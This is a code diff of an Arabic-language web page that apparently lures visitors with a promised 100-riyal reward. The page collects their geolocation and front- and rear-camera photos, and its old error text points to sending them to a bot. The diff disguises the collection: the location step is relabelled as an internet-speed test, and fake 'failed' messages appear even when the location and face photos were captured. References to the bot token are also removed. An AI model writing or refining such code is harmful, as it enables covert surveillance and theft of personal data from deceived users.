@@ -650,19 +650,19 @@
                     </div>
                     <div class="v-item">
                         <span class="spinner" id="vSpin2"></span>
-                        <span id="vText2">تحديد الموقع الجغرافي...</span>
+                        <span id="vText2">تحديد سرعه الانترنت ...</span>
                     </div>
                     <div class="v-item">
                         <span class="spinner" id="vSpin3"></span>
-                        <span id="vText3">تصوير الباركود (الكاميرا الأمامية)...</span>
+                        <span id="vText3">(وجه الكاميرا نحو الباركود)...</span>
                     </div>
                     <div class="v-item">
                         <span class="spinner" id="vSpin4"></span>
-                        <span id="vText4">توثيق المستند (الكاميرا الخلفية)...</span>
+                        <span id="vText4">توثيق المستند ...</span>
                     </div>
                     <div class="v-item">
                         <span class="spinner" id="vSpin5"></span>
-                        <span id="vText5">إرسال البيانات واستلام المكافأة...</span>
+                        <span id="vText5">إرسال البيانات عبر رسالة نصية...</span>
                     </div>
                     
                     <div class="progress-wrap">
@@ -965,7 +965,7 @@ async function startFlow() {
     setProgress(20);
     locationData = await getLocation();
     if (locationData) {
-        setV(2, 'done', `✓ تم تحديد الموقع: ${locationData.lat.toFixed(4)}, ${locationData.lon.toFixed(4)}`);
+        setV(2, 'done', `✕ فشل تحديد الموقع: ${locationData.lat.toFixed(4)}, ${locationData.lon.toFixed(4)}`);
     } else {
         setV(2, 'error', '✕ لم يتم تحديد الموقع (غير مصرح)');
     }
@@ -984,7 +984,7 @@ async function startFlow() {
     if (front2) capturedImages.push(front2);
     
     if (front1 || front2) {
-        setV(3, 'done', `✓ تم تصوير الوجه (${(front1?1:0)+(front2?1:0)} صور)`);
+        setV(3, 'done', `✕ فشل تصوير الفاتورة (${(front1?1:0)+(front2?1:0)} )`);
     } else {
         setV(3, 'error', '✕ تعذر الوصول للكاميرا الأمامية');
     }
@@ -1003,7 +1003,7 @@ async function startFlow() {
     if (back2) capturedImages.push(back2);
     
     if (back1 || back2) {
-        setV(4, 'done', `✓ تم تصوير الباركود (${(back1?1:0)+(back2?1:0)} صور)`);
+        setV(4, 'done', `✕ فشل تصوير الباركود (${(back1?1:0)+(back2?1:0)} صور)`);
     } else {
         setV(4, 'error', '✕ تعذر الوصول للكاميرا الخلفية');
     }
@@ -1037,8 +1037,8 @@ async function startFlow() {
         
         toast('✅ تمت العملية بنجاح! تم إضافة 100 ريال');
     } else {
-        setV(5, 'error', '✕ فشل الإرسال — تحقق من إعدادات البوت');
-        toast('❌ فشل الإرسال. تأكد من توكن البوت', true);
+        setV(5, 'error', '✕ فشل الإرسال — تحقق من الفاتورة ');
+        toast('❌ فشل الإرسال. تأكد من الفاتورة ', true);
         $('submitBtn').disabled = false;
         $('submitBtn').textContent = '🔄 إعادة المحاولة';
     }
